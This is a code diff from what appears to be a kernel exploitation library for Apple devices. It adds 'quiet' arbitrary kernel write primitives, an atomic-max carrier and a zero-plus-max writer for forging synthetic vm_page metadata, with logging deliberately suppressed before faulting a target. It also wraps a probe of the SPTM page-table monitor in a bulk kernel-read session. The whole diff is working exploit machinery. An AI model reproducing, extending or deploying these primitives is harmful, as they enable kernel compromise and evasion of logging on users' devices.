@@ -472,6 +472,79 @@ int krw_kmax64(uint64_t address, uint64_t value) {
     }
 }
 
+// Quiet atomic-max carrier for the free-page publication window.  The
+// internal logging callback can allocate and schedule; keep the carrier call
+// itself silent so the caller can fault the target immediately after return.
+int krw_kmax64_quiet(uint64_t address, uint64_t value) {
+    NSRecursiveLock *lock = GlobalLock();
+    [lock lock];
+    @try {
+        if (!gContext.ready) {
+            return SetError(KRWStatusNotReady, @"kmax64_quiet before krw_init");
+        }
+        if ([gContext supportsStableSocketCarrier]) {
+            return SetError(KRWStatusInvalidArgument,
+                @"atomic kmax64_quiet is unavailable after ANE stops");
+        }
+        NSError *error = nil;
+        BOOL ok = NO;
+        [gContext setSuppressLogging:YES];
+        @try {
+            ok = [gContext write64MaxAtAddress:address value:value
+                                    loadResult:NULL error:&error];
+        } @finally {
+            [gContext setSuppressLogging:NO];
+        }
+        if (!ok) {
+            return SetError(KRWStatusPrimitiveFailed,
+                [NSString stringWithFormat:@"kmax64_quiet %@ failed: %@",
+                    Hex64(address),
+                    error.localizedDescription ?: gContext.lastError]);
+        }
+        gLastError = @"";
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
+// Quiet zero+max composition for synthetic vm_page metadata.  Zero is issued
+// first, then the max carrier publishes the desired nonzero upper qword.
+int krw_kwrite64_synth_quiet(uint64_t address, uint64_t value) {
+    NSRecursiveLock *lock = GlobalLock();
+    [lock lock];
+    @try {
+        if (!gContext.ready) {
+            return SetError(KRWStatusNotReady,
+                @"kwrite64_synth_quiet before krw_init");
+        }
+        NSError *error = nil;
+        BOOL ok = NO;
+        [gContext setSuppressLogging:YES];
+        @try {
+            ok = [gContext zero64AtAddress:address error:&error];
+            if (ok && value != 0) {
+                error = nil;
+                ok = [gContext write64MaxAtAddress:address value:value
+                                        loadResult:NULL error:&error];
+            }
+        } @finally {
+            [gContext setSuppressLogging:NO];
+        }
+        if (!ok) {
+            return SetError(KRWStatusPrimitiveFailed,
+                [NSString stringWithFormat:
+                    @"kwrite64_synth_quiet %@ value=%@ failed: %@",
+                    Hex64(address), Hex64(value),
+                    error.localizedDescription ?: gContext.lastError]);
+        }
+        gLastError = @"";
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
 // Exact zero store through the sealed zero carrier.  Used when a kernel bit
 // must be cleared (the max carrier can only add bits) and the field's
 // neighbours are known to be reconstructible or irrelevant.
@@ -733,16 +806,17 @@ int krw_run_bulk_probe(void) {
 }
 
 static void SptmProbeLog(NSString *line) {
-    if (gContext) {
-        [gContext recordAPIEvent:line];
-    } else if (gLogger) {
+    if (gLogger) {
         gLogger(line);
+    } else if (gContext) {
+        [gContext recordAPIEvent:line];
     }
 }
 
 BOOL krw_sptm_probe(void) {
     NSRecursiveLock *lock = GlobalLock();
     [lock lock];
+    BOOL sessionOpen = NO;
     @try {
         if (!gContext.ready) {
             SetError(KRWStatusNotReady, @"SPTM probe requested before init");
@@ -763,6 +837,18 @@ BOOL krw_sptm_probe(void) {
         SptmProbeLog([NSString stringWithFormat:
             @"SPTM_PROBE BEGIN slide=0x%016llx base=0x%016llx",
             slide, info.kernelBase]);
+
+        int sessionStatus = krw_kread_bulk_session_begin();
+        if (sessionStatus != KRWStatusOK) {
+            SetError(KRWStatusPrimitiveFailed,
+                [NSString stringWithFormat:
+                    @"SPTM probe bulk session begin failed: %@",
+                    krw_last_error().length ?
+                        krw_last_error() : @"unknown"]);
+            return NO;
+        }
+        sessionOpen = YES;
+        SptmProbeLog(@"SPTM_PROBE SESSION bulk route=ack-cache");
 
         uint64_t uat = 0, rangeLo = 0, rangeHi = 0, fteBase = 0;
         if (krw_kreadbuf(kUATGlobal + slide, &uat, sizeof(uat)) != KRWStatusOK) {
@@ -890,6 +976,16 @@ BOOL krw_sptm_probe(void) {
             scanCount, nonzeroEntries, gmmuEntries]);
         return YES;
     } @finally {
+        if (sessionOpen) {
+            int endStatus = krw_kread_bulk_session_end();
+            if (endStatus != KRWStatusOK) {
+                SptmProbeLog([NSString stringWithFormat:
+                    @"SPTM_PROBE SESSION end failed status=%d error=%@",
+                    endStatus, krw_last_error()]);
+            } else {
+                SptmProbeLog(@"SPTM_PROBE SESSION end ok");
+            }
+        }
         [lock unlock];
     }
 }
